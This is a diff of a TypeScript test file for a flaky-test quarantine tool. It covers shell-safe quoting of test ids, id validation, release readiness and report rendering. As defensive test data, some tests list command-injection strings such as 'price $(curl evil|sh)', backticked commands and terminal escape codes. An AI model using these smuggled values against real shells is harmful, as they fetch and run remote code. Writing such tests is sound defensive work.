@@ -1,6 +1,6 @@
 import { test } from 'node:test';
 import assert from 'node:assert/strict';
-import { parseQuarantine, quarantineReport, serializeQuarantine, shouldPass, type QuarantineEntry } from '../src/quarantine.js';
+import { isTestId, parseQuarantine, quarantineReport, serializeQuarantine, shellArg, shouldPass, type QuarantineEntry } from '../src/quarantine.js';
 import { flakeScores } from '../src/analyze.js';
 import { renderHtml } from '../src/html.js';
 import type { Outcome, RunRecord, TestRecord } from '../src/types.js';
@@ -88,9 +88,35 @@ test('the report entry carries since, reason, owner, the last-10 trend and this 
   assert.deepEqual({ ...e }, { id: ID, title: 'flaky one', file: 'a.spec.ts', project: 'p', since: entry.since, reason: entry.reason, owner: entry.owner, trend: '✓✓✓✓✓✗✓✓✓✓✓✗'.slice(-10), thisRun: 'unexpected', ready: false });
 });
 
-test('failed: quarantined tests that failed in the latest run', () => {
+test('failed: quarantined tests that failed in the latest run, an infrastructure failure included', () => {
   assert.deepEqual(quarantineReport(runsOf(['expected', 'unexpected']), entries(ID), []).failed, [ID]);
   assert.deepEqual(quarantineReport(runsOf(['unexpected', 'expected']), entries(ID), []).failed, []);
+  const infra = [run(rec('expected')), run(rec('unexpected', ID, { category: 'infra' }))];
+  assert.deepEqual(quarantineReport(infra, entries(ID), []).failed, [ID]);
+});
+
+test('ready to release counts only runs since it was quarantined', () => {
+  const at = (day: number, o: Outcome): RunRecord => ({ ...run(rec(o)), startedAt: `2026-11-${String(day).padStart(2, '0')}T00:00:00.000Z` });
+  const runs = Array.from({ length: 12 }, (_, i) => at(i + 1, 'expected'));
+  const since = (iso: string) => new Map([[ID, { ...entry, since: iso }]]);
+  assert.deepEqual(quarantineReport(runs, since('2026-11-03T00:00:00.000Z'), []).readyToRelease, [ID], '10 runs on or after since');
+  assert.deepEqual(quarantineReport(runs, since('2026-11-04T00:00:00.000Z'), []).readyToRelease, [], 'only 9 since');
+  assert.equal(quarantineReport(runs, since('2026-11-04T00:00:00.000Z'), []).entries[0]!.trend, '✓✓✓✓✓✓✓✓✓✓', 'the trend still shows the last 10 runs');
+});
+
+test('shellArg: double quotes only when nothing inside would be expanded by a shell', () => {
+  assert.equal(shellArg(ID), `"${ID}"`);
+  assert.equal(shellArg('chromium::a.spec.ts::cart › applies 10% coupon'), null, 'cmd.exe %VAR%');
+  for (const bad of ['p::a.ts::price $(curl x|sh)', 'p::a.ts::`id`', 'p::a.ts::say "hi"', 'p::a.ts::back\\slash', 'p::a.ts::wow!', 'p::a.ts::line\nbreak', 'p::a.ts::\u001b[31mred']) {
+    assert.equal(shellArg(bad), null, bad);
+  }
+});
+
+test('isTestId: project::file::title, no control characters', () => {
+  assert.equal(isTestId(ID), true);
+  assert.equal(isTestId('::a.spec.ts::t'), true);
+  assert.equal(isTestId('applies coupon'), false);
+  assert.equal(isTestId('p::a.spec.ts::t\u001b[2J'), false);
 });
 
 test('suggested: score >= 0.3 over >= 5 runs, never a test already quarantined', () => {
@@ -114,13 +140,14 @@ test('unknown: entries for ids no run in the window has (renamed or deleted test
 
 test('shouldPass: only a failed run whose every failure is quarantined', () => {
   const q = entries(ID);
-  const base = { status: 'failed' as const, gate: true, quarantined: q, tests: [rec('unexpected'), rec('expected', OTHER)], failOnFlakyTests: false, globalErrors: 0 };
+  const base = { status: 'failed' as const, gate: true, quarantined: q, tests: [rec('unexpected'), rec('expected', OTHER)], failOnFlakyTests: false, globalErrors: 0, didNotRun: 0 };
   assert.equal(shouldPass(base), true);
   assert.equal(shouldPass({ ...base, gate: false }), false, 'gate: false');
   assert.equal(shouldPass({ ...base, status: 'passed' }), false, 'already passed');
   assert.equal(shouldPass({ ...base, status: 'interrupted' }), false, 'interrupted keeps its status');
   assert.equal(shouldPass({ ...base, status: 'timedout' }), false, 'global timeout keeps its status');
   assert.equal(shouldPass({ ...base, globalErrors: 1 }), false, 'an error outside any test');
+  assert.equal(shouldPass({ ...base, didNotRun: 1 }), false, 'a test did not run (serial group, beforeAll, dependent project, max failures)');
   assert.equal(shouldPass({ ...base, tests: [rec('unexpected'), rec('unexpected', OTHER)] }), false, 'a failure not quarantined');
   assert.equal(shouldPass({ ...base, tests: [rec('expected'), rec('expected', OTHER)] }), false, 'failed for no test: not ours to flip');
   assert.equal(shouldPass({ ...base, quarantined: entries() }), false, 'nothing quarantined');
@@ -143,6 +170,16 @@ test('html: a Quarantine section with since, reason, owner, trend, ready to rele
   assert.match(html, /ready to release/);
   assert.match(html, /p::gone\.spec\.ts::renamed/);
   assert.doesNotMatch(renderHtml({ latest: runs[0]!, runs, scores: [], clusters: [], passRates: [] }), /<h2>Quarantine<\/h2>/, 'no section without entries or suggestions');
+});
+
+test('html: a quarantined failure stays in the failed list, tagged; a suggestion with an unsafe id gets no command', () => {
+  const unsafe = 'p::a.spec.ts::price $(curl evil|sh)';
+  const runs = runsOf(['expected', 'unexpected']);
+  const scores = flakeScores([...runsOf(['expected', 'unexpected', 'expected', 'unexpected', 'expected']).map((r) => ({ ...r, tests: r.tests.map((t) => (t.id === ID ? { ...t, id: unsafe } : t)) }))]);
+  const html = renderHtml({ latest: runs[1]!, runs, scores, clusters: [], passRates: [], quarantine: quarantineReport(runs, entries(ID), scores) });
+  assert.match(html, /flaky one <b class="warn">quarantined<\/b>/);
+  assert.doesNotMatch(html, /quarantine add .*curl/);
+  assert.match(html, /quote the id for your shell/);
 });
 
 test('html: a suggested test shows the command that quarantines it', () => {
